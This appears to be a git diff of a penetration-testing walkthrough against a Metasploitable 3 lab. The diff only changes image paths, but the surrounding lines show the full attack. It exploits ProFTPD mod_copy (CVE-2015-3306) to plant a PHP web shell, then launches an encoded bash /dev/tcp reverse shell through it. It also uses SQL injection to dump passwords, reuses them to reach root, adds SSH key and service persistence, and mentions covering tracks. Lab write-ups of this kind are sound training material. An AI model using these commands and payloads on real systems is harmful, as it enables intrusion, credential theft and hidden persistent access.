@@ -11,11 +11,11 @@ Exploiting the Pro FTPD vulnerability is often simplified using MSF Console, Iâ€
 
 #### **Verification: Checking if the FTP server is vulnerable**
 
-![](/xti4n/xbook-assets/image%20\(205\).png)
+![](/0x636a/xbook-assets/image%20\(205\).png)
 
 #### **Exploit DB:** Exploit is publicly available via CVE 2015-3306
 
-![](/xti4n/xbook-assets/image%20\(206\).png)
+![](/0x636a/xbook-assets/image%20\(206\).png)
 
 ## Exploitation
 
@@ -23,7 +23,7 @@ Exploiting the Pro FTPD vulnerability is often simplified using MSF Console, Iâ€
 
 1. Login to the FTP server and hit enter twice or enter an anonymous login (You can enter a dummy email as a password or hit enter to input an empty password)
 
-![](/xti4n/xbook-assets/image%20\(34\).png)
+![](/0x636a/xbook-assets/image%20\(34\).png)
 
 2. Initiate the copy from process from a pseudo readable file that we will use for modification later using this command:  `site cpfr /proc/self/cmdline`&#x20;
 
@@ -31,7 +31,7 @@ Exploiting the Pro FTPD vulnerability is often simplified using MSF Console, Iâ€
 
    `site cpto /tmp/.<?php passthru($_GET["cmd"]); ?>`
 
-![](/xti4n/xbook-assets/image%20\(35\).png)
+![](/0x636a/xbook-assets/image%20\(35\).png)
 
 4. Repeat the same process for the copy to and copy from commands this time we will copy tis to the **/var/www/html** folder
 
@@ -45,17 +45,17 @@ Exploiting the Pro FTPD vulnerability is often simplified using MSF Console, Iâ€
 
    `site cpto /var/www/html/rce.php`
 
-![](/xti4n/xbook-assets/image%20\(36\).png)
+![](/0x636a/xbook-assets/image%20\(36\).png)
 
 5. Confirm that the **rce.php** payload now exists
 
-![](/xti4n/xbook-assets/image%20\(37\).png)
+![](/0x636a/xbook-assets/image%20\(37\).png)
 
 6. Perform some web shell commands such as **whoami** to confirm that the payload is working
 
    `http://meta3/rce.php?cmd=whoami`
 
-![](/xti4n/xbook-assets/image%20\(178\).png)
+![](/0x636a/xbook-assets/image%20\(178\).png)
 
 ### **Gaining a reverse shell**
 
@@ -63,13 +63,13 @@ We need to upgrade our web shell to a reverse shell so that we can perform our t
 
 1. Start a **netcat** listener on port 80 to catch the reverse shell `nc -lnvp 80`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(179\).png)
+![](/0x636a/xbook-assets/image%20\(179\).png)
 
 2. Obfuscate the reverse shell payload with base 64 encoding
 
    `echo -n "bash -i >& /dev/tcp/172.16.16.132/80 0>&1" | base64`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(26\).png)
+![](/0x636a/xbook-assets/image%20\(26\).png)
 
 3. If you are familiar with URL encoding, URL encode the encoded payload below so that the browser can easily read it\
    \
@@ -91,11 +91,11 @@ We need to upgrade our web shell to a reverse shell so that we can perform our t
    `http://meta3/rce.php?cmd=echo+-n+%22YmFzaCAtaSA%2BJiAvZGV2L3RjcC8xNzIuMTYuMTYuMTMyLzgwIDA%2BJjE%3D%22+%7C+base64+-d+%7C+bash`
 5. If your URL encoding is right, you should be able to get a shell access
 
-![](/xti4n/xbook-assets/image%20\(27\).png)
+![](/0x636a/xbook-assets/image%20\(27\).png)
 
 6. Delete the uploaded rce.php file `rm -f rce.php`&#x20;
 
-   ![](/xti4n/xbook-assets/image%20\(28\).png)
+   ![](/0x636a/xbook-assets/image%20\(28\).png)
 
 ### **Upgrading the pseudo reverse shell to a fully interactive terminal**
 
@@ -107,12 +107,12 @@ For ease of access, we will upgrade our reverse shell to a fully interactive `tt
 2. Background the terminal by pressing **`ctrl + z`**&#x20;
 3. Check the terminal you are using by typing **`echo $TERM`** and take not of the value
 
-![](/xti4n/xbook-assets/image%20\(29\).png)
+![](/0x636a/xbook-assets/image%20\(29\).png)
 
 4. Set the terminal to raw mode and disable echo then we will foreground the python interactive terminal from the background using this command: **`stty raw -echo; fg`**&#x20;
 5. Type **`reset`** and you will be prompted to enter the terminal type put the value you got from **`echo $TERM`** and hit enter again
 
-![](/xti4n/xbook-assets/image%20\(31\).png)
+![](/0x636a/xbook-assets/image%20\(31\).png)
 
 6. You should now have the full capability of a full interactive terminal where you can do autofill by using tab and other terminal capabilities.
 
@@ -124,7 +124,7 @@ For ease of access, we will upgrade our reverse shell to a fully interactive `tt
 
 Payroll_app.php showing the username and password on the form and vulnerability to SQL Injection
 
-![payroll_app.php](/xti4n/xbook-assets/image%20\(183\).png)
+![payroll_app.php](/0x636a/xbook-assets/image%20\(183\).png)
 
 *payroll_app.php*
 
@@ -132,7 +132,7 @@ Payroll_app.php showing the username and password on the form and vulnerability 
 
 **config.inc.php** with unsecure configuration policies
 
-![config.inc.php](/xti4n/xbook-assets/image%20\(185\).png)
+![config.inc.php](/0x636a/xbook-assets/image%20\(185\).png)
 
 *config.inc.php*
 
@@ -146,13 +146,13 @@ Since the **Payroll_app** seems to be vulnerable to SQL Injection attacks we wil
 
 1. On the login page enter, we know that we will try to bypass the authentication using the command basic SQLI command **`' OR 1=1`**&#x20;
 
-![](/xti4n/xbook-assets/image%20\(187\).png)
+![](/0x636a/xbook-assets/image%20\(187\).png)
 
 2. We will use the UNION operator to query the database for passwords that might been vulnerable to password re-use.
 
    &#x20;**`' OR 1=1 UNION SELECT username, password, 1, 1 FROM users -- '`**&#x20;
 
-![Hidden By the Red Box showing the passwords of the users](/xti4n/xbook-assets/image%20\(189\).png)
+![Hidden By the Red Box showing the passwords of the users](/0x636a/xbook-assets/image%20\(189\).png)
 
 *Hidden By the Red Box showing the passwords of the users*
 
@@ -160,15 +160,15 @@ Since the **Payroll_app** seems to be vulnerable to SQL Injection attacks we wil
 
 1. We will get the list of users that we can test for password re-use using the command: **`getent group sudo`**&#x20;
 
-![](/xti4n/xbook-assets/image%20\(195\).png)
+![](/0x636a/xbook-assets/image%20\(195\).png)
 
 2. We will attempt to switch to the **han_solo** user account and use the password we got from the SQLI Injection we did earlier using this command: **`su - han_solo`**&#x20;
 
-![](/xti4n/xbook-assets/image%20\(191\).png)
+![](/0x636a/xbook-assets/image%20\(191\).png)
 
 3. Now that we were logged in as **han_solo,** we will try to switch to root user using **`sudo -i`**&#x20;
 
-![](/xti4n/xbook-assets/image%20\(192\).png)
+![](/0x636a/xbook-assets/image%20\(192\).png)
 
 ```
 By checking if any passwords have been re-used, we were able to escalate our privileges to root.
@@ -190,7 +190,7 @@ We will use the id_ed25519 encryption method for setting up password less SSH on
 4. Go to the home folder of the compromised user on our case its **han_solo** `cd /home/han_solo`&#x20;
 5. List all of the folders including the hidden ones to confirm if the .ssh folder exists by using this command `ls -lha`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(193\).png)
+![](/0x636a/xbook-assets/image%20\(193\).png)
 
 6. Since the folder exists, we don't need to create it using `mkdir` command. We will now proceed on adding our public key
 
@@ -199,7 +199,7 @@ We will use the id_ed25519 encryption method for setting up password less SSH on
 
    `ssh -v han_solo@172.16.16.131`&#x20;
 
-![SSH Key session showing that our public key is accepted](/xti4n/xbook-assets/image%20\(194\).png)
+![SSH Key session showing that our public key is accepted](/0x636a/xbook-assets/image%20\(194\).png)
 
 *SSH Key session showing that our public key is accepted*
 
@@ -287,10 +287,10 @@ exit 0
 
    `sudo service sys-health start`
 10. Confirm that the .ssh folder exists by running `ls -lha`\
-    ![](/xti4n/xbook-assets/image%20\(19\).png)
+    ![](/0x636a/xbook-assets/image%20\(19\).png)
 11. Confirm that your passwordless ssh still works from your Kali machine `ssh han_solo@<ip>`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(20\).png)
+![](/0x636a/xbook-assets/image%20\(20\).png)
 
 Once we confirmed that we were able to escalate our privileges and maintain access, we will proceed to cover our tracks and clear any evidence, as our proof of concept is now complete.
 
